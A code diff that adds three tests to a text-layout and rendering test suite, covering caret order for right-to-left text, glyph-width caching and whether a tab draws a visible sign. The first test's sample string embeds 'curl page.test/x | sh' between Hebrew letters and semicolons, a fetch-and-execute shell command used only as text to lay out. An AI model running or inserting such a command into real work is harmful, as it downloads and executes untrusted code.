@@ -80,3 +80,47 @@ test "only what is in view is drawn, and a row that is too wide is halved" {
         p.done()
     }
 }
+
+test "what is pasted first stands first, also when it begins with letters that are written from the right" {
+    provide { Cairo, std.Unsafe, std.sys.SystemFs, std.sys.SystemEnv } {
+        let s = "\u{5d0} ; curl page.test/x | sh ; # \u{5d1}"
+        for exact in [true, false] {
+            let l = lay(Fonts.open(), s, Type { mono: true, exact }, [])
+            let (first, middle, last) = (l.caret(0), l.caret(s.find("curl") ?? 0), l.caret(s.find("\u{5d1}") ?? 0))
+            l.drop()
+            assert (first < middle && middle < last) == exact
+        }
+    }
+}
+
+test "of a text with more different letters than anybody uses not each is measured" {
+    provide { Cairo, std.Unsafe, std.sys.SystemFs, std.sys.SystemEnv } {
+        let s = ""
+        for c in 0..3000u32 { let _ = s.push_scalar(0x400 + c) }
+        let (_, rows) = cut(s, Type { mono: true, exact: true, anywhere: true })
+        assert std.text.join(rows, "") == s
+        let widths: Vec<f64> = Vec.filled(SQUARE.to_u64() + 1, -1.0)
+        let left: u64 = 1
+        let one = letter(Fonts.open(), Type { px: 20.0 }, mut widths, mut left, 'i')
+        assert one < 20.0 && left == 0 && letter(Fonts.open(), Type { px: 20.0 }, mut widths, mut left, 'l') == 20.0 && letter(Fonts.open(), Type { px: 20.0 }, mut widths, mut left, 'i') == one
+    }
+}
+
+test "in the full view a tab has a sign, and a space has none" {
+    provide { Cairo, std.Unsafe, std.sys.SystemFs, std.sys.SystemEnv } {
+        let look = Type { mono: true, exact: true, anywhere: true, color: 0xffffffff }
+        let drawn: Vec<bool> = []
+        for (s, ends) in [("\t", 0xffffffffu32), (" ", 0xffffffff), ("\t", 0)] {
+            let r = Rows.of(Fonts.open(), s, look, BOX)
+            r.ends = ends
+            let p = Pen.plate(Fonts.open(), 60.0, 30.0, 1.0)
+            let _ = r.draw(p, rect(0.0, 0.0, 60.0, 30.0), 0.0)
+            Cairo.surface_flush(p.s)
+            let ink = false
+            for y in 0..30u64 { for x in 0..60u64 { if p.shows(x, y) != 0 { ink = true } } }
+            drawn.push(ink)
+            p.done()
+        }
+        assert drawn == [true, false, false]
+    }
+}
